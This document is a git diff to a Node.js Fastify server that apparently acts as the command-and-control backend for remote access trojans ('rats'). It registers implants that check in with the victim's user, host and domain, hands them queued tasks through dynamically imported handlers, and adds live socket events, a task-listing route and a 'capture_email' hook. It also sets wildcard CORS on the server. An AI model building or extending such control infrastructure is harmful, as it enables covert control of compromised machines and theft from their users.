@@ -11,6 +11,12 @@ const fastify = Fastify({
   bodyLimit: 19922944
 })
 
+//just for development
+import fastify_cors from 'fastify-cors'
+fastify.register(fastify_cors, {
+  origin: '*'
+})
+
 //add a wildcard type handler for all unsupported types
 fastify.addContentTypeParser('*', function (req, payload, done) {
   var data = ''
@@ -20,7 +26,11 @@ fastify.addContentTypeParser('*', function (req, payload, done) {
   })
 })
 
-fastify.register(fastify_io, {})
+fastify.register(fastify_io, {
+  "cors": {
+    "origin": "*"
+  }
+})
 fastify.register(fastify_cookie)
 
 // Import Swagger Options
@@ -156,6 +166,7 @@ fastify.route({
   }
 })
 
+
 fastify.route({
   method: ['GET'],
   url: '/api/rats/:rat_info/get_task',
@@ -173,11 +184,7 @@ fastify.route({
   },
   handler: async function (req, reply) {
     let rat_info = Buffer.from(req.params.rat_info, 'base64').toString('utf8')
-    let rat_id = rat_info.split(':')[0]
-    let imp_id = rat_info.split(':')[1]
-    let user = rat_info.split(':')[2]
-    let host = rat_info.split(':')[3]
-    let domain = rat_info.split(':')[4]
+    let [rat_id, imp_id, user, host, domain] = [...rat_info.split(':')]
     console.log(rat_id)
     //Check if rat already exists
     let rat_check = db.prepare(`SELECT * FROM rats WHERE id = $rat_id`)
@@ -185,6 +192,7 @@ fastify.route({
     if (rat_check_result) {
       //Update last seen
       let rat_update = db.prepare(`UPDATE rats SET last_seen = $last_seen WHERE id = $rat_id`)
+      fastify.io.emit('rat_update', { id: rat_id, last_seen: Date.now() })
       rat_update.run({ rat_id, last_seen: Date.now() })
       //Check if the rat has a task waiting
       let get_current_task = db.prepare(`SELECT id, task_handler, parameters FROM tasks WHERE completed_at=0 AND rat_id=$rat_id`)
@@ -194,7 +202,7 @@ fastify.route({
         console.log(current_task)
         //update task to retrieved
         let task_update = db.prepare(`UPDATE tasks SET retrieved_at = $retrieved_at WHERE id = $task_id`)
-        task_update.run({ task_id, retrieved_at: Date.now() })
+        task_update.run({ task_id: task_id, retrieved_at: Date.now() })
         //Pass execution to task handler
         let { TaskHandler } = await import(current_task.task_handler)
         active_implant_handlers[task_id] = new TaskHandler(current_task)
@@ -207,10 +215,35 @@ fastify.route({
       let new_rat = db.prepare(`INSERT INTO rats (id, imp_id, domain, host, user, first_seen, last_seen) VALUES ($rat_id, $imp_id, $domain, $host, $user, $first_seen, $last_seen)`)
       let first_seen = new Date().getTime()
       let last_seen = first_seen
+      //emit new_rat event
+      fastify.io.emit('new_rat', { id: rat_id, imp_id: imp_id, domain: domain, host: host, user: user, first_seen: first_seen, last_seen: last_seen })
       new_rat.run({ rat_id, imp_id, domain, host, user, first_seen, last_seen })
       console.log(`New rat ${rat_info}`)
       reply.type('text/plain').send('')
     }
+  }
+})
+
+//API route to get all tasks for a given rat
+fastify.route({
+  method: ['GET'],
+  url: '/api/rats/:rat_id/tasks',
+  schema: {
+    security: [{ cookieAuth: [] }],
+    description: 'Get a list of all tasks for a given rat',
+    tags: ['Task', 'Rat'],
+    summary: 'get a list of all tasks for a given rat',
+    response: {
+      200: {
+        description: 'Successful response',
+        type: 'array'
+      }
+    }
+  },
+  handler: async function (req, reply) {
+    let rat_id = req.params.rat_id
+    let tasks = db.prepare(`SELECT * FROM tasks WHERE rat_id = $rat_id`).all({ rat_id: rat_id })
+    reply.type('application/json').send(tasks)
   }
 })
 
@@ -389,7 +422,7 @@ fastify.route({
 fastify.ready(function (err) {
   if (err) throw err
   fastify.io.on('connect', function (socket) {
-    console.info('Socket connected!', socket.id)
+    console.log('Socket connected!', socket.id)
     socket.on("capture_email", function (data) {
       console.log("capturing email")
       captureMail(fastify.io)
